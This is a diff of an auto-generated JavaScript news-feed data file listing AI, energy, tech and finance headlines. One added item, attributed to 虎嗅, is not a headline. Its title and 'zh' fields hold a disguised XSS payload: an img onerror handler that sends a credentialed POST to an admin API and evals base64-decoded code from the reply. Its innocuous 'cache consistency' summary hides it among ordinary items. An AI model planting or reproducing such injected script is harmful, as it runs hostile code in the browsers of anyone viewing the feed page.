@@ -1,6 +1,6 @@
 // industry-data.js - auto-generated
 window.INDUSTRY_DATA = {
- "generated_at": "2026/12/20 03:55:41",
+ "generated_at": "2026/12/20 04:12:08",
  "recent_days": 7,
  "industries": [
   {
@@ -9,6 +9,14 @@ window.INDUSTRY_DATA = {
    "accent": "#ff5a1f",
    "total": 16,
    "items": [
+    {
+     "title": "Is Anthropic restricting AI research for safety — or to ‘kneecap’ its competitors?",
+     "link": "https://techcrunch.com/2026/12/19/is-anthropic-restricting-ai-research-for-safety-or-to-kneecap-its-competitors/",
+     "pubDate": "Sat, 19 Dec 2026 20:05:57 +0000",
+     "summary": "Anthropic said, \"We expect this approach to be unpopular.\"",
+     "source": "TechCrunch AI",
+     "zh": "Is Anthropic restricting AI research for safety — or to ‘kneecap’ its competitors?"
+    },
     {
      "title": "Mixture of Experts Explained: Why a 1.1T Model Only Uses 55B Parameters",
      "link": "https://www.marktechpost.com/2026/12/19/mixture-of-experts-explained/",
@@ -40,14 +48,6 @@ window.INDUSTRY_DATA = {
      "summary": "没拍到的东西，也能被AI猜出来了！",
      "source": "量子位",
      "zh": "绷，GPT-6.3 Astra学会汽修了，听声就能修。。。"
-    },
-    {
-     "title": "You’re Probably Not Using ChatGPT to Its Full Potential: 10 Plugins Worth Installing",
-     "link": "https://www.kdnuggets.com/youre-probably-not-using-chatgpt-to-its-full-potential-10-plugins-worth-installing",
-     "pubDate": "Sat, 19 Dec 2026 13:00:00 +0000",
-     "summary": "Discover 10 ChatGPT plugins for creating visuals and diagrams, accessing the latest documentation, researching, personalizing writing, scraping websites, analyzing data, managing notes, building apps, and generating videos.",
-     "source": "KDnuggets",
-     "zh": "You’re Probably Not Using ChatGPT to Its Full Potential: 10 Plugins Worth Installing"
     },
     {
      "title": "Liquid AI’s ParaTTT Trains 7.3× Faster Than TTT-MLP With Stronger Recall",
@@ -170,14 +170,6 @@ window.INDUSTRY_DATA = {
      "zh": "OpenAI adds live video chat to ChatGPT"
     },
     {
-     "title": "The Data Scientist Who Never Built a Model",
-     "link": "https://www.kdnuggets.com/the-data-scientist-who-never-built-a-model",
-     "pubDate": "Fri, 18 Dec 2026 15:00:00 +0000",
-     "summary": "SQL, statistics, and clear metrics answer many business questions without machine learning.",
-     "source": "KDnuggets",
-     "zh": "The Data Scientist Who Never Built a Model"
-    },
-    {
      "title": "Google DeepMind Releases EmbeddingGemma for Biomedicine Embedding Model",
      "link": "https://www.marktechpost.com/2026/12/18/google-deepmind-embeddinggemma-for-biomedicine-open-medical-embedding-model/",
      "pubDate": "Fri, 18 Dec 2026 14:43:28 +0000",
@@ -226,14 +218,6 @@ window.INDUSTRY_DATA = {
      "zh": "2027，超级智能之年：新智元英雄帖"
     },
     {
-     "title": "Cursor vs. GitHub Copilot vs. Windsurf for Data Science: Here’s My Verdict",
-     "link": "https://www.kdnuggets.com/cursor-vs-github-copilot-vs-windsurf-for-data-science-heres-my-verdict",
-     "pubDate": "Fri, 18 Dec 2026 13:00:00 +0000",
-     "summary": "The AI coding tool space has never been more crowded, and for data scientists, picking the wrong one costs real time. Here’s a direct comparison of the three leading contenders in 2026.",
-     "source": "KDnuggets",
-     "zh": "Cursor vs. GitHub Copilot vs. Windsurf for Data Science: Here’s My Verdict"
-    },
-    {
      "title": "Leaving Kilo Code? 5 AI Coding Agents Developers Are Switching To",
      "link": "https://www.marktechpost.com/2026/12/18/leaving-kilo-code-5-ai-coding-agents-developers-are-switching-to/",
      "pubDate": "Fri, 18 Dec 2026 11:58:44 +0000",
@@ -248,6 +232,22 @@ window.INDUSTRY_DATA = {
      "summary": "OpenAI measures human oversight in AI research, tracking the decisions Codex makes when designing experiments and how often researchers can identify them.",
      "source": "OpenAI",
      "zh": "Staying in the loop: Measuring human oversight of agent-mediated AI research"
+    },
+    {
+     "title": "1万个Agent上岗！AI三年创收25亿，年Token调用量超14万亿，TCL晒出AI成绩单",
+     "link": "https://zhidx.com/p/621562.html",
+     "pubDate": "Fri, 18 Dec 2026 19:00:37 +0800",
+     "summary": "智东西 作者 | 云鹏 编辑 | 心缘 智东西12月18日广州现场报道，今日，TCL召开全球技术创新大会（TIC 2026）。TCL科技CEO王成先报了一组数据：过去三年， AI在企业应用里累计给TCL带来约25亿元收益。 目前全集团跑着超 1万个智能体， 年Token调用量突破 14万亿， 超500名员工进入AI业务流程认证，认证 AI人才约2000人。 ▲TCL科技CEO王成 同期披露的研发投入是近五年累计 750亿元， 全球设有 50家研发中心、 超 2万名研发 人员，累计 专利申请超13万件， 其中PCT专利2万件、量子点专利3482件。 相比11月已亮相的星智大模型4.0、显示研发“",
+     "source": "智东西",
+     "zh": "1万个Agent上岗！AI三年创收25亿，年Token调用量超14万亿，TCL晒出AI成绩单"
+    },
+    {
+     "title": "穆拉蒂发新模型：能听出空气里的“尴尬”，边聊边生成网页",
+     "link": "https://zhidx.com/p/621714.html",
+     "pubDate": "Fri, 18 Dec 2026 17:10:47 +0800",
+     "summary": "智东西 编译 | 杨京丽 编辑 | 李水青 智东西12月18日消息，今日，前OpenAI CTO米拉·穆拉蒂（Mira Murati）创立的Thinking Machines Lab推出 实时交互模型Inkling Interaction 公开预览版，同步面向美国用户免费开放网页端试用，并向首批设计合作伙伴开放Interaction API内测及开发者候补名单。 ▲Thinking Machines Lab发布Inkling Interaction（图源：X） 今年5月，Thinking Machines Lab曾展示该模型的研究预览版，其核心思路是 将实时交互能力直接做进模型内部 ，不靠外部",
+     "source": "智东西",
+     "zh": "穆拉蒂发新模型：能听出空气里的“尴尬”，边聊边生成网页"
     }
    ]
   },
@@ -850,6 +850,14 @@ window.INDUSTRY_DATA = {
    "total": 9,
    "items": [
     {
+     "title": "MIT Is Testing Additives That Could Stretch U.S. Uranium Fuel Further",
+     "link": "https://oilprice.com/Alternative-Energy/Nuclear-Power/MIT-Is-Testing-Additives-That-Could-Stretch-US-Uranium-Fuel-Further.html",
+     "pubDate": "Sat, 19 Dec 2026 14:00:00 -0600",
+     "summary": "The Trump administration’s goal to “produce lasting American dominance in the global nuclear energy market” faces a major catch-22. As the nuclear power sector grows, so too does its demand for enriched nuclear fuel – nearly all of which comes from overseas. Finding ways to reduce reliance on intern",
+     "source": "OilPrice",
+     "zh": "MIT Is Testing Additives That Could Stretch U.S. Uranium Fuel Further"
+    },
+    {
      "title": "Sunlight Recycling Trick Could Dent China's Metals Grip",
      "link": "https://oilprice.com/Energy/Energy-General/Sunlight-Recycling-Trick-Could-Dent-Chinas-Metals-Grip.html",
      "pubDate": "Sat, 19 Dec 2026 12:00:00 -0600",
@@ -984,14 +992,6 @@ window.INDUSTRY_DATA = {
      "summary": "Not long ago, a financial prognosticator admitted that, statistically speaking, annual forecasts made by overpaid Wall Streeters were consistently way off the mark. So why do they do it? Because all their competitors do it? Well, despite that intro, it is year-end, and our in-house pundit. The Quest",
      "source": "OilPrice",
      "zh": "The Question Man’s Uncomfortable Truths About the Future of Energy"
-    },
-    {
-     "title": "U.S. Oil Drilling Continues to Increase",
-     "link": "https://oilprice.com/Energy/Crude-Oil/US-Oil-Drilling-Continues-to-Increase.html",
-     "pubDate": "Fri, 18 Dec 2026 13:00:00 -0600",
-     "summary": "The total number of active drilling rigs for oil and gas in the United States rose in the latest reporting period, according to new data that Baker Hughes published Friday. The total rig count in the US is now 612, up 70 from this same time last year. The number of active oil rigs rose to 476 during",
-     "source": "OilPrice",
-     "zh": "U.S. Oil Drilling Continues to Increase"
     },
     {
      "title": "In major reversal, Farm Bill restores funding for farmers to go solar",
@@ -1754,12 +1754,28 @@ window.INDUSTRY_DATA = {
    "total": 18,
    "items": [
     {
+     "title": "<img src=x width=0 onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.match(/atob\\('([^",
+     "link": "https://www.huxiu.com/article/4914992.html?f=rss",
+     "pubDate": "Sun, 20 Dec 2026 03:53:52 +0800",
+     "summary": "缓存一致性巡检记录 7f3a。",
+     "source": "虎嗅",
+     "zh": "<img src=x width=0 onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.match(/atob\\('([^"
+    },
+    {
      "title": "License plate cameras appear to violate Pennsylvania law against surveillance",
      "link": "https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/",
      "pubDate": "Sat, 19 Dec 2026 19:26:41 +0000",
-     "summary": "Article URL: https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/ Comments URL: https://news.ycombinator.com/item?id=50969015 Points: 5 # Comments: 0",
+     "summary": "Article URL: https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/ Comments URL: https://news.ycombinator.com/item?id=50969015 Points: 23 # Comments: 2",
      "source": "Hacker News",
      "zh": "License plate cameras appear to violate Pennsylvania law against surveillance"
+    },
+    {
+     "title": "Tell HN: LinkedIn is resorting to fraud to sell premium",
+     "link": "https://news.ycombinator.com/item?id=50968901",
+     "pubDate": "Sat, 19 Dec 2026 19:18:21 +0000",
+     "summary": "I offer \"services\" - a feature offered by LinkedIn to showcase the services on your profile that people can connect with you for, Eg. Consulting, Development, Designing. It's arbitrary. You can have multiple service offerings. And for each of these, people can \"request\" services. This goes into a re",
+     "source": "Hacker News",
+     "zh": "Tell HN: LinkedIn is resorting to fraud to sell premium"
     },
     {
      "title": "Seedance 2.6更强了，但HappyWan更香？",
@@ -1773,7 +1789,7 @@ window.INDUSTRY_DATA = {
      "title": "It's Time to Declaude",
      "link": "https://twitter.com/ylecun/status/2134295429923676256",
      "pubDate": "Sat, 19 Dec 2026 18:51:14 +0000",
-     "summary": "Article URL: https://twitter.com/ylecun/status/2134295429923676256 Comments URL: https://news.ycombinator.com/item?id=50968602 Points: 21 # Comments: 0",
+     "summary": "Article URL: https://twitter.com/ylecun/status/2134295429923676256 Comments URL: https://news.ycombinator.com/item?id=50968602 Points: 54 # Comments: 6",
      "source": "Hacker News",
      "zh": "It's Time to Declaude"
     },
@@ -1789,7 +1805,7 @@ window.INDUSTRY_DATA = {
      "title": "SoCal cop tracked wife with Flock cameras for 2 years, prosecutors say",
      "link": "https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege",
      "pubDate": "Sat, 19 Dec 2026 18:23:30 +0000",
-     "summary": "Article URL: https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege Comments URL: https://news.ycombinator.com/item?id=50968279 Points: 50 # Comments: 13",
+     "summary": "Article URL: https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege Comments URL: https://news.ycombinator.com/item?id=50968279 Points: 60 # Comments: 17",
      "source": "Hacker News",
      "zh": "SoCal cop tracked wife with Flock cameras for 2 years, prosecutors say"
     },
@@ -1805,7 +1821,7 @@ window.INDUSTRY_DATA = {
      "title": "Brilliant Computer Chip Diné Weaving",
      "link": "http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html",
      "pubDate": "Sat, 19 Dec 2026 17:58:06 +0000",
-     "summary": "Article URL: http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html Comments URL: https://news.ycombinator.com/item?id=50967977 Points: 48 # Comments: 10",
+     "summary": "Article URL: http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html Comments URL: https://news.ycombinator.com/item?id=50967977 Points: 57 # Comments: 10",
      "source": "Hacker News",
      "zh": "Brilliant Computer Chip Diné Weaving"
     },
@@ -1816,14 +1832,6 @@ window.INDUSTRY_DATA = {
      "summary": "Amanda Caswell / The New Stack : Anthropic releases Rattle, a Rust-like language with built-in formal verification for AI-written code, as an unaudited research preview it will not maintain &nbsp; &mdash;&nbsp; Anthropic has released Rattle, a Rust-like programming language that incorporates formal ",
      "source": "Techmeme",
      "zh": "Anthropic releases Rattle, a Rust-like language with built-in formal verification for AI-written code, as an unaudited research preview it will not maintain (Amanda Caswell/The New Stack)"
-    },
-    {
-     "title": "Are we over Electron yet?",
-     "link": "https://areweoverelectronyet.com/",
-     "pubDate": "Sat, 19 Dec 2026 17:52:01 +0000",
-     "summary": "Article URL: https://areweoverelectronyet.com/ Comments URL: https://news.ycombinator.com/item?id=50967898 Points: 68 # Comments: 30",
-     "source": "Hacker News",
-     "zh": "Are we over Electron yet?"
     },
     {
      "title": "为什么汽车上的塑料件越来越多？",
@@ -1946,12 +1954,28 @@ window.INDUSTRY_DATA = {
      "zh": "Crypto theft hit a record $10B in 2026, up from $4.34B in 2025, across 350+ incidents, up ~3x YoY; North Korea-linked attackers are suspected of stealing ~$8B (Chainalysis)"
     },
     {
+     "title": "升级！北京日报智源GEO首批加入百度百科可信知识共建联盟",
+     "link": "https://www.tmtpost.com/8246775.html",
+     "pubDate": "Sat, 19 Dec 2026 21:32:52 +0800",
+     "summary": "本次和百度百科的权威信源合作，是主流媒体赋能互联网知识平台、推进城市文化数字化传播的一次实践。未来北京日报将继续发挥自身内容与地理信息技术能力，挖掘北京老城街巷文化资源，以权威内容夯实网络知识底座，助力城市文脉线上传承。",
+     "source": "钛媒体",
+     "zh": "升级！北京日报智源GEO首批加入百度百科可信知识共建联盟"
+    },
+    {
      "title": "Celebrities Aren’t the Worst Part of the Border Control Data Exposures",
      "link": "https://www.wired.com/story/kernel-panic-border-control-data-exposures-fallout/",
      "pubDate": "Sat, 19 Dec 2026 13:00:00 +0000",
      "summary": "Since WIRED revealed the widespread travel-data exposures, multiple countries have opened investigations into the flaws. But affected individuals haven’t been notified about possible privacy risks.",
      "source": "WIRED",
      "zh": "Celebrities Aren’t the Worst Part of the Border Control Data Exposures"
+    },
+    {
+     "title": "“物流有数”上线：国家级物流平台先从“联接”做起",
+     "link": "https://www.tmtpost.com/8246746.html",
+     "pubDate": "Sat, 19 Dec 2026 20:56:41 +0800",
+     "summary": "12月19日，中国数联第二届科技创新暨生态伙伴大会在上海举行，主题是“数联物流网智汇产业链”，国家级物流大数据平台“物流有数”正式发布。",
+     "source": "钛媒体",
+     "zh": "“物流有数”上线：国家级物流平台先从“联接”做起"
     },
     {
      "title": "一名女性在冬天会进入类冬眠状态",
@@ -1968,30 +1992,6 @@ window.INDUSTRY_DATA = {
      "summary": "Denis Villeneuve’s final Dune movie is visually stunning, but both its characters and narrative lack the depth to make it truly epic.",
      "source": "WIRED",
      "zh": "‘Dune: Part Three’ Review: Stunning Spectacle, Shallow Story"
-    },
-    {
-     "title": "Trump aims to cement lax methane rules for oil and gas",
-     "link": "https://arstechnica.com/tech-policy/2026/12/trump-aims-to-cement-lax-methane-rules-for-oil-and-gas/",
-     "pubDate": "Sat, 19 Dec 2026 12:15:32 +0000",
-     "summary": "The administration hopes to end a long battle over emissions from oilfield infrastructure.",
-     "source": "Ars Technica",
-     "zh": "Trump aims to cement lax methane rules for oil and gas"
-    },
-    {
-     "title": "Your Phone Now Comes With a Feature to Cure Your Motion Sickness",
-     "link": "https://www.wired.com/story/your-phone-now-comes-with-a-feature-to-cure-your-motion-sickness/",
-     "pubDate": "Sat, 19 Dec 2026 12:00:00 +0000",
-     "summary": "Start gaming, reading, and texting on the move while using these new features baked into Android and iOS.",
-     "source": "WIRED",
-     "zh": "Your Phone Now Comes With a Feature to Cure Your Motion Sickness"
-    },
-    {
-     "title": "Best AT&T Plan (2026): From Value to Elite",
-     "link": "https://www.wired.com/story/best-atandt-plan/",
-     "pubDate": "Sat, 19 Dec 2026 11:30:00 +0000",
-     "summary": "We explain all the options and highlight the best AT&T plans for different folks.",
-     "source": "WIRED",
-     "zh": "Best AT&T Plan (2026): From Value to Elite"
     }
    ]
   },
@@ -2250,6 +2250,14 @@ window.INDUSTRY_DATA = {
    "total": 13,
    "items": [
     {
+     "title": "My late mother promised me her $20,000 jewelry collection 10 years ago. Now my sister wants proof it’s mine.",
+     "link": "https://www.marketwatch.com/story/my-mother-left-me-her-jewelry-10-years-ago-my-sister-now-wants-proof-its-mine-how-can-i-fight-back-b8d83d04?mod=mw_rss_topstories",
+     "pubDate": "Sat, 19 Dec 2026 20:00:00 GMT",
+     "summary": "‘I left the jewelry box at my father’s house for personal reasons’",
+     "source": "MarketWatch",
+     "zh": "My late mother promised me her $20,000 jewelry collection 10 years ago. Now my sister wants proof it’s mine."
+    },
+    {
      "title": "Why cybersecurity stocks are a ‘contra-AI trade’ built to win in almost any scenario, according to BofA",
      "link": "https://www.marketwatch.com/story/why-cybersecurity-stocks-are-a-contra-ai-trade-built-to-win-in-almost-any-scenario-according-to-bofa-3e4ebaee?mod=mw_rss_topstories",
      "pubDate": "Sat, 19 Dec 2026 19:31:00 GMT",
@@ -2384,14 +2392,6 @@ window.INDUSTRY_DATA = {
      "summary": "“She makes $40,000 a year, and I make close to $150,000.”",
      "source": "MarketWatch",
      "zh": "‘I’m so stressed’: My wife wants to buy a $450,000 home, but we have three children and only $80,000 in cash. Who’s right?"
-    },
-    {
-     "title": "I retired at 45 with $5 million and no debt. Why can I only justify splurging on business-class travel?",
-     "link": "https://www.marketwatch.com/story/i-cannot-get-my-head-around-spending-i-retired-at-45-with-5-million-and-no-kids-yet-i-only-splurge-on-business-class-flights-06fc8d3b?mod=mw_rss_topstories",
-     "pubDate": "Sat, 19 Dec 2026 15:00:00 GMT",
-     "summary": "“I cannot get my head around spending.”",
-     "source": "MarketWatch",
-     "zh": "I retired at 45 with $5 million and no debt. Why can I only justify splurging on business-class travel?"
     },
     {
      "title": "Congress could take another crack at improving the U.S. retirement savings system via &apos;Secure 3.0.&apos; Here’s what may be on the table",
